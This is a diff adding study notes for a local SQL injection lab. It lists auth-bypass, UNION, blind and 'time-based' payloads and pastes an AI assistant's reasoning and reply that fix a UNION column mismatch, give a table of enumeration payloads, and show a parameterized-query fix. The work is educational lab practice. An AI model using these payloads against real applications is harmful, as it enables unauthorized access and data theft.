@@ -1,0 +1,272 @@
+HOW TO DO SQL INJECTION 
+1. AUTHENTICATION BYPASS 
+use this in admin 
+     admin' OR '1'='1  --------username 
+     anything   ---------------password
+2.UNION INJECTION
+      go to dashboard after login 
+       go to search bar
+ in search bar and type 
+        ' UNION SELECT 1, 2, 3, secret_flag FROM secrets--
+       
+3.BLIND INJECTION
+Restart your app: python app.py
+  Go to:   http://127.0.0.1:5000/blind?check=admin' OR '1'='1
+4.TIME-BASED INJECTION
+in this 
+Restart your app: python app.py
+Go to: http://127.0.0.1:5000/time?check=admin' OR '1'='1
+Expected: "User Exists! (True)"
+you can also do -----------admin' AND (SELECT CASE WHEN (1=1) THEN 1 ELSE 0 END)--
+and this too 
+     
+UNION VULNERABLILTY
+<think>
+The user is getting a UNION error because the number of columns in the two SELECT statements don't match. This is a common SQLi learning point!
+
+The original query is:
+```sql
+SELECT * FROM users WHERE username LIKE '%{search_query}%'
+```
+
+The `users` table has 3 columns: `id`, `username`, `password`, `role` (4 columns based on the init_db.py)
+
+Wait, let me check the init_db.py again:
+```python
+cursor.execute('''
+    CREATE TABLE users (
+        id INTEGER PRIMARY KEY AUTOINCREMENT,
+        username TEXT,
+        password TEXT,
+        role TEXT
+    )
+''')
+```
+
+So the users table has 4 columns: id, username, password, role
+
+But the secrets table has:
+```python
+cursor.execute('''
+    CREATE TABLE secrets (
+        id INTEGER PRIMARY KEY AUTOINCREMENT,
+        secret_flag TEXT
+    )
+''')
+```
+
+So secrets has 2 columns: id, secret_flag
+
+When doing UNION, both SELECT statements must have the **same number of columns** with compatible data types.
+
+The user's payload was:
+```sql
+' UNION SELECT 1, secret_flag, 3 FROM secrets--
+```
+
+This has 3 columns, but the users table has 4 columns. That's why it's failing!
+
+I need to explain this to the user and give them the correct payload with 4 columns to match the users table structure.
+
+Correct payload should be:
+```sql
+' UNION SELECT 1, 2, 3, secret_flag FROM secrets--
+```
+
+Or better yet, since we want to see the flag, we should match the column structure:
+```sql
+' UNION SELECT id, username, password, secret_flag FROM secrets--
+```
+
+But wait, the secrets table only has 2 columns (id, secret_flag). So we need to use NULL or placeholder values for the missing columns.
+
+Correct payload:
+```sql
+' UNION SELECT 1, 2, 3, secret_flag FROM secrets--
+```
+
+This gives us 4 columns to match the users table (id, username, password, role).
+
+Let me explain this clearly to the user.
+
+</think>Perfect! This error is actually a **great learning moment**! 🎓
+
+The error tells you exactly what's wrong with your UNION injection. Let me explain and fix it.
+
+---
+
+## 🔍 Understanding the Error
+
+### The Error Message:
+```
+SELECTs to the left and right of UNION do not have the same number of result columns
+```
+
+### What It Means:
+- **UNION requires both SELECT statements to have the SAME number of columns**
+- Your `users` table has **4 columns**: `id`, `username`, `password`, `role`
+- Your `secrets` table has **2 columns**: `id`, `secret_flag`
+- Your payload only selected **3 columns**, but the users table has **4**
+
+---
+
+## ✅ The Correct Payload
+
+### Your Table Structure:
+
+**Users Table (4 columns):**
+| id | username | password | role |
+|----|----------|----------|------|
+| 1 | alice | password123 | user |
+| 2 | bob | secret456 | user |
+| 3 | admin | supersecret | admin |
+
+**Secrets Table (2 columns):**
+| id | secret_flag |
+|----|-------------|
+| 1 | FLAG{SQLi_Simulator_Safe_Lab} |
+
+### The Fix:
+You need to match the **4 columns** from the users table:
+
+```sql
+' UNION SELECT 1, 2, 3, secret_flag FROM secrets--
+```
+
+**Why this works:**
+- `1` = matches `id` column
+- `2` = matches `username` column
+- `3` = matches `password` column
+- `secret_flag` = matches `role` column (this is where the flag appears!)
+
+---
+
+## 🧪 Try This Now
+
+1. **Go to Dashboard** → **Search Bar**
+2. **Enter this payload:**
+   ```sql
+   ' UNION SELECT 1, 2, 3, secret_flag FROM secrets--
+   ```
+3. **Click Search**
+
+**Expected Result:**
+You should see a new row in the table with the **Secret Flag** in the "Role" column!
+
+---
+
+## 📊 Visual Explanation
+
+### Original Query (Before Injection):
+```sql
+SELECT * FROM users WHERE username LIKE '%search_term%'
+```
+**Columns:** `id`, `username`, `password`, `role` (4 columns)
+
+### Your Injected Query:
+```sql
+SELECT * FROM users WHERE username LIKE '% UNION SELECT 1, 2, 3, secret_flag FROM secrets--%'
+```
+
+**Combined:**
+```sql
+SELECT * FROM users WHERE username LIKE '%'
+UNION SELECT 1, 2, 3, secret_flag FROM secrets--
+```
+
+**Result:**
+| id | username | password | role |
+|----|----------|----------|------|
+| 1 | alice | password123 | user |
+| 2 | bob | secret456 | user |
+| 3 | admin | supersecret | admin |
+| 1 | 2 | 3 | FLAG{SQLi_Simulator_Safe_Lab} |
+
+---
+
+## 🛡️ How to Secure This Vulnerability
+
+### Vulnerable Code (Current):
+```python
+query = f"SELECT * FROM users WHERE username LIKE '%{search_query}%'"
+```
+
+### Secure Code (Fixed):
+```python
+# Use parameterized queries
+query = "SELECT * FROM users WHERE username LIKE ?"
+cursor.execute(query, (f"%{search_query}%",))
+```
+
+**Why This Works:**
+- The input is treated as **data**, not SQL code
+- Even if someone tries `' UNION SELECT...`, it will search for that text literally
+- No UNION injection possible!
+
+---
+
+## 📋 Quick Reference: UNION Column Matching
+
+| Table | Columns | Count |
+|-------|---------|-------|
+| `users` | `id`, `username`, `password`, `role` | **4** |
+| `secrets` | `id`, `secret_flag` | **2** |
+
+### Common UNION Payloads:
+
+| Goal | Payload |
+|------|---------|
+| Show all users | `' UNION SELECT 1, 2, 3, 4 FROM users--` |
+| Get secret flag | `' UNION SELECT 1, 2, 3, secret_flag FROM secrets--` |
+| Get DB version | `' UNION SELECT 1, 2, 3, sqlite_version()--` |
+| Get table names | `' UNION SELECT 1, 2, 3, name FROM sqlite_master WHERE type='table'--` |
+
+---
+
+## 🎯 Your Next Steps
+
+### ✅ Step 1: Fix the Union Payload
+Try the correct payload with 4 columns:
+```sql
+' UNION SELECT 1, 2, 3, secret_flag FROM secrets--
+```
+
+### ✅ Step 2: Secure the Code
+Update your `app.py` to use parameterized queries:
+
+```python
+# OLD (Vulnerable)
+query = f"SELECT * FROM users WHERE username LIKE '%{search_query}%'"
+
+# NEW (Secure)
+query = "SELECT * FROM users WHERE username LIKE ?"
+cursor.execute(query, (f"%{search_query}%",))
+```
+
+### ✅ Step 3: Test the Fix
+1. Apply the secure code
+2. Restart the app
+3. Try the injection payload again
+4. It should **fail** (because the input is treated as data, not code)
+
+---
+
+## 📚 Summary of All Levels
+
+| Level | Goal | Payload | Status |
+|-------|------|---------|--------|
+| **1. Auth Bypass** | Login without password | `admin' OR '1'='1` | ✅ Done |
+| **2. Union Injection** | Get hidden data | `' UNION SELECT 1, 2, 3, secret_flag FROM secrets--` | 🔄 Fix Now |
+| **3. Blind Injection** | Extract via True/False | `admin' OR '1'='1` | ✅ Done |
+| **4. Time-Based** | Extract via delay | (Add endpoint) | 📋 Next |
+| **5. Defense** | Fix all vulnerabilities | Parameterized queries | 📋 Next |
+
+---
+
+## 🚀 Try It Now!
+
+1. **Enter the correct payload** in the search bar
+2. **Tell me if you see the flag**
+3. **Then we'll move to securing the code**
+
+Let me know when you've tried the correct payload! 😊
